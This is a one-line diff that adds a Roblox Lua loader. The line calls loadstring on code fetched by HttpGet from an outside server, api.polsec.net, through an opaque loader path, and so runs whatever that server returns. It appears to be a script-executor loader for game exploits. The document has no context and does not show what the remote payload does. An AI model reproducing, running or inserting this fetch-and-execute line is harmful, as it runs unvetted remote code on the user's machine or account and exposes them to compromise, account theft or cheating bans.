@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.polsec.net/loader/60de00b1af75282f/bc88cf1977f0a657", true))()
